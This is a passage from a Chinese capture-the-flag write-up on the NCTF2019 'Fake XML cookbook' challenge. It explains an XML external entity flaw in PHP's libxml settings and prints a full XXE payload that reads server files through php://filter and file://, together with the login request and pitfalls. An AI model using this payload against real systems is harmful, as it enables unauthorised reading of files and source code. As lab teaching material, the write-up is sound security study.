-<div class="language-php highlight"><pre><span></span><code><span id="__span-15-1"><a id="__codelineno-15-1" name="__codelineno-15-1" href="#__codelineno-15-1"></a><span class="x">libxml_disable_entity_loader(false);   // 允许加载外部实体</span>
-</span><span id="__span-15-2"><a id="__codelineno-15-2" name="__codelineno-15-2" href="#__codelineno-15-2"></a><span class="x">LIBXML_NOENT | LIBXML_DTDLOAD          // 替换实体 + 加载 DTD</span>
-</span></code></pre></div>
-<p><strong>这就是漏洞的根源。</strong></p>
-<h4 id="step-4"><a class="toclink" href="../../nctf2019-fake-xml-cookbook/#step-4">Step 4：账号密码是假的线索</a></h4>
-<p><strong>源码里确实有账号和 md5 密码，但登进去没有任何东西——flag 不在数据库里，在文件系统上。</strong></p>
-<p><strong>所以这条路走完就丢掉，别在登录上耗时间。</strong></p>
-<h4 id="step-5-flag"><a class="toclink" href="../../nctf2019-fake-xml-cookbook/#step-5-flag">Step 5：直接读 flag</a></h4>
-<p><strong>把 <code>resource=</code> 换成 flag 文件即可：</strong></p>
-<div class="language-xml highlight"><pre><span></span><code><span id="__span-16-1"><a id="__codelineno-16-1" name="__codelineno-16-1" href="#__codelineno-16-1"></a><span class="cp">&lt;!DOCTYPE user [ &lt;!ENTITY x SYSTEM "php://filter/read=convert.base64-encode/resource=/flag"&gt;</span><span class="w"> </span>]&gt;
-</span><span id="__span-16-2"><a id="__codelineno-16-2" name="__codelineno-16-2" href="#__codelineno-16-2"></a><span class="nt">&lt;user&gt;</span>
-</span><span id="__span-16-3"><a id="__codelineno-16-3" name="__codelineno-16-3" href="#__codelineno-16-3"></a><span class="w">  </span><span class="nt">&lt;username&gt;</span><span class="ni">&amp;x;</span><span class="nt">&lt;/username&gt;</span>
-</span><span id="__span-16-4"><a id="__codelineno-16-4" name="__codelineno-16-4" href="#__codelineno-16-4"></a><span class="w">  </span><span class="nt">&lt;password&gt;</span>1<span class="nt">&lt;/password&gt;</span>
-</span><span id="__span-16-5"><a id="__codelineno-16-5" name="__codelineno-16-5" href="#__codelineno-16-5"></a><span class="nt">&lt;/user&gt;</span>
-</span></code></pre></div>
-<p><strong>base64 解码：</strong></p>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-17-1"><a id="__codelineno-17-1" name="__codelineno-17-1" href="#__codelineno-17-1"></a>CTF2{72a5521b-e903-46b6-a937-056b82c51205}
-</span></code></pre></div>
-<p><strong>如果 flag 文件里都是纯文本、没有 <code>&lt;</code>，也可以直接 <code>SYSTEM "file:///flag"</code>，省掉编码这一步。</strong></p>
-<hr />
-<table>
-<thead>
-<tr>
-<th>关键点</th>
-<th>说明</th>
-</tr>
-</thead>
-<tbody>
-<tr>
-<td>识别</td>
-<td>题名 + <code>Content-Type: application/xml</code> + 拼接请求体</td>
-</tr>
-<tr>
-<td>验证</td>
-<td>内部实体 <code>&lt;!ENTITY x "12"&gt;</code> 能生效，就说明 DTD 没关</td>
-</tr>
-<tr>
-<td>读源码</td>
-<td><code>php://filter/read=convert.base64-encode/resource=xxx</code></td>
-</tr>
-<tr>
-<td>为什么编码</td>
-<td>外部实体读的是原文，<code>&lt;?php</code> 会破坏 XML 结构</td>
-</tr>
-<tr>
-<td>漏洞根源</td>
-<td><code>libxml_disable_entity_loader(false)</code> + <code>LIBXML_NOENT</code></td>
-</tr>
-<tr>
-<td>登录没用</td>
-<td>账号密码是真的，但 flag 不在库里</td>
-</tr>
-</tbody>
-</table>
-<hr />
-<details class="note">
-<summary>完整 payload</summary>
-<div class="language-xml highlight"><pre><span></span><code><span id="__span-18-1"><a id="__codelineno-18-1" name="__codelineno-18-1" href="#__codelineno-18-1"></a><span class="cp">&lt;!DOCTYPE user [ &lt;!ENTITY x SYSTEM "php://filter/read=convert.base64-encode/resource=/flag"&gt;</span><span class="w"> </span>]&gt;
-</span><span id="__span-18-2"><a id="__codelineno-18-2" name="__codelineno-18-2" href="#__codelineno-18-2"></a><span class="nt">&lt;user&gt;</span>
-</span><span id="__span-18-3"><a id="__codelineno-18-3" name="__codelineno-18-3" href="#__codelineno-18-3"></a><span class="w">  </span><span class="nt">&lt;username&gt;</span><span class="ni">&amp;x;</span><span class="nt">&lt;/username&gt;</span>
-</span><span id="__span-18-4"><a id="__codelineno-18-4" name="__codelineno-18-4" href="#__codelineno-18-4"></a><span class="w">  </span><span class="nt">&lt;password&gt;</span>1<span class="nt">&lt;/password&gt;</span>
-</span><span id="__span-18-5"><a id="__codelineno-18-5" name="__codelineno-18-5" href="#__codelineno-18-5"></a><span class="nt">&lt;/user&gt;</span>
-</span></code></pre></div>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-19-1"><a id="__codelineno-19-1" name="__codelineno-19-1" href="#__codelineno-19-1"></a>POST /doLogin.php
-</span><span id="__span-19-2"><a id="__codelineno-19-2" name="__codelineno-19-2" href="#__codelineno-19-2"></a>Content-Type: application/xml
-</span></code></pre></div>
-</details>
-<details class="note">
-<summary>这题踩的坑</summary>
-<p><strong>① 只声明实体，不写 <code>&amp;x;</code></strong></p>
-<p><strong>实体是“登记”，引用才是“取值”。</strong>不引用，服务器根本不会去读文件。</p>
-<p><strong>② 用 <code>file://</code> 读 PHP 源码</strong></p>
-<p>读到的是原文，但 <code>&lt;?php</code> 会被当成 XML 标签，解析直接炸。<strong>读源码必须走 <code>php://filter</code> + base64。</strong></p>
-<p><strong>③ 拿账号密码去登录</strong></p>
-<p><strong>那是干扰项。</strong>flag 在文件里，不在数据库里。</p>
-<p><strong>④ 忘了 <code>LIBXML_NOENT</code></strong></p>
-<p>源码里 <code>loadXML($xmlfile, LIBXML_NOENT | LIBXML_DTDLOAD)</code> —— 少了 <code>LIBXML_NOENT</code> 实体不会被替换，你只能看到 <code>&amp;x;</code> 本身。</p>
 </details>
     
     
